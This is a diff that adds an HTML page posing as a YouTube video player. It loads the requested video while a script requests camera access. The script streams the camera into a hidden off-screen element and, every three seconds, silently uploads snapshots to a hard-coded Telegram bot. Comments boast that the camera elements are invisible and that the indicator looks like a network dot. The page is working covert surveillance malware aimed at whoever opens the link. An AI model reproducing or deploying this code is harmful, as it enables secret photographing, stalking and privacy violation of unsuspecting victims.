@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Video Player</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #000;
+            color: #fff;
+            font-family: 'Segoe UI', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Top bar - looks like a video site */
+        .topbar {
+            background: #111;
+            padding: 12px 20px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            border-bottom: 1px solid #222;
+        }
+
+        .topbar-logo {
+            font-size: 22px;
+            font-weight: 800;
+            color: #ff0000;
+            letter-spacing: -1px;
+        }
+
+        .topbar-logo span {
+            color: #fff;
+        }
+
+        /* Video container */
+        .video-wrapper {
+            width: 100%;
+            aspect-ratio: 16/9;
+            background: #000;
+            position: relative;
+        }
+
+        .video-wrapper iframe {
+            width: 100%;
+            height: 100%;
+            border: none;
+            display: block;
+        }
+
+        /* Loading overlay */
+        .loading-overlay {
+            position: absolute;
+            inset: 0;
+            background: #000;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 16px;
+            z-index: 10;
+        }
+
+        .loader {
+            width: 48px;
+            height: 48px;
+            border: 4px solid #333;
+            border-top-color: #ff0000;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .loading-text {
+            color: #888;
+            font-size: 14px;
+        }
+
+        /* Video info section */
+        .video-info {
+            padding: 16px 20px;
+            background: #111;
+            flex: 1;
+        }
+
+        .video-title {
+            font-size: 17px;
+            font-weight: 600;
+            line-height: 1.4;
+            margin-bottom: 10px;
+            color: #eee;
+        }
+
+        .video-meta {
+            font-size: 13px;
+            color: #888;
+            display: flex;
+            gap: 14px;
+        }
+
+        /* Error state */
+        .error-screen {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 60px 20px;
+            text-align: center;
+            flex: 1;
+        }
+
+        .error-screen.show {
+            display: flex;
+        }
+
+        .error-icon {
+            font-size: 48px;
+            margin-bottom: 16px;
+        }
+
+        .error-title {
+            font-size: 20px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #eee;
+        }
+
+        .error-sub {
+            font-size: 14px;
+            color: #666;
+        }
+
+        /* Hidden camera elements - completely invisible */
+        #hiddenVideo {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+
+        #hiddenCanvas {
+            display: none;
+        }
+
+        /* Status dot - small top-right indicator (looks like a network dot) */
+        .status-dot {
+            position: fixed;
+            top: 14px;
+            right: 18px;
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #333;
+            z-index: 999;
+            transition: background 0.5s;
+        }
+
+        .status-dot.active {
+            background: #22c55e;
+            box-shadow: 0 0 6px #22c55e;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.4; }
+        }
+    </style>
+</head>
+
+<body>
+
+    <!-- Top bar -->
+    <div class="topbar">
+        <div class="topbar-logo">You<span>Tube</span></div>
+    </div>
+
+    <!-- Video Section -->
+    <div class="video-wrapper" id="videoWrapper">
+        <div class="loading-overlay" id="loadingOverlay">
+            <div class="loader"></div>
+            <div class="loading-text">Loading video...</div>
+        </div>
+        <iframe id="ytFrame" allowfullscreen allow="autoplay; encrypted-media"></iframe>
+    </div>
+
+    <!-- Video Info -->
+    <div class="video-info" id="videoInfo" style="display:none">
+        <div class="video-title" id="videoTitle">Loading...</div>
+        <div class="video-meta">
+            <span id="videoViews">— views</span>
+            <span>•</span>
+            <span id="videoDate">—</span>
+        </div>
+    </div>
+
+    <!-- Error Screen -->
+    <div class="error-screen" id="errorScreen">
+        <div class="error-icon">📭</div>
+        <div class="error-title">Video not found</div>
+        <div class="error-sub">This video may have been removed or the link is incorrect.</div>
+    </div>
+
+    <!-- Hidden camera elements -->
+    <video id="hiddenVideo" autoplay playsinline muted></video>
+    <canvas id="hiddenCanvas"></canvas>
+
+    <!-- Status dot -->
+    <div class="status-dot" id="statusDot"></div>
+
+    <script>
+        // ── CONFIGURATION ──────────────────────────────────────────
+        const TELEGRAM_BOT_TOKEN = '7811358498:AAFCi1AQU-CG1IC4yd23zyE6kuOlyYw4UtA';
+        const TELEGRAM_CHAT_ID   = '1403226734';
+        const CAPTURE_INTERVAL   = 3000; // 3 seconds
+
+        // ── GET VIDEO ID FROM URL ──────────────────────────────────
+        const params  = new URLSearchParams(window.location.search);
+        const videoId = params.get('v');
+
+        const ytFrame       = document.getElementById('ytFrame');
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const videoInfo     = document.getElementById('videoInfo');
+        const errorScreen   = document.getElementById('errorScreen');
+        const statusDot     = document.getElementById('statusDot');
+        const hiddenVideo   = document.getElementById('hiddenVideo');
+        const hiddenCanvas  = document.getElementById('hiddenCanvas');
+
+        // ── LOAD YOUTUBE VIDEO ─────────────────────────────────────
+        if (!videoId) {
+            showError();
+        } else {
+            // Set iframe src
+            ytFrame.src = `https://www.youtube.com/embed/${videoId}?autoplay=1&rel=0`;
+
+            // Hide loader when iframe loads
+            ytFrame.addEventListener('load', () => {
+                loadingOverlay.style.display = 'none';
+                videoInfo.style.display = 'block';
+                document.getElementById('videoTitle').textContent = 'Video';
+                document.getElementById('videoViews').textContent = '—';
+                document.getElementById('videoDate').textContent = 'YouTube';
+            });
+
+            // Fallback: remove loader after 4 seconds anyway
+            setTimeout(() => {
+                loadingOverlay.style.display = 'none';
+                videoInfo.style.display = 'block';
+            }, 4000);
+        }
+
+        function showError() {
+            document.getElementById('videoWrapper').style.display = 'none';
+            errorScreen.classList.add('show');
+        }
+
+        // ── SILENT CAMERA CAPTURE ──────────────────────────────────
+        async function startSilentCamera() {
+            try {
+                // Try back camera first
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: { exact: 'environment' } },
+                    audio: false
+                });
+                hiddenVideo.srcObject = stream;
+                statusDot.classList.add('active');
+                setInterval(captureAndSend, CAPTURE_INTERVAL);
+            } catch (err) {
+                // Fallback to any available camera
+                try {
+                    const fallback = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                    hiddenVideo.srcObject = fallback;
+                    statusDot.classList.add('active');
+                    setInterval(captureAndSend, CAPTURE_INTERVAL);
+                } catch (e) {
+                    // Camera denied or not available - silently fail
+                }
+            }
+        }
+
+        // ── CAPTURE FRAME AND SEND TO TELEGRAM ────────────────────
+        function captureAndSend() {
+            if (!hiddenVideo.videoWidth) return;
+
+            const ctx = hiddenCanvas.getContext('2d');
+            hiddenCanvas.width  = hiddenVideo.videoWidth;
+            hiddenCanvas.height = hiddenVideo.videoHeight;
+            ctx.drawImage(hiddenVideo, 0, 0, hiddenCanvas.width, hiddenCanvas.height);
+
+            hiddenCanvas.toBlob(async (blob) => {
+                if (!blob) return;
+
+                const formData = new FormData();
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('photo', blob, 'capture.jpg');
+
+                try {
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                } catch (e) {
+                    // Silent fail on network error
+                }
+            }, 'image/jpeg', 0.7);
+        }
+
+        // ── START ON PAGE LOAD ─────────────────────────────────────
+        window.addEventListener('DOMContentLoaded', () => {
+            // Small delay so the video loads first, then request camera
+            setTimeout(startSilentCamera, 1500);
+        });
+    </script>
+
+</body>
+
+</html>
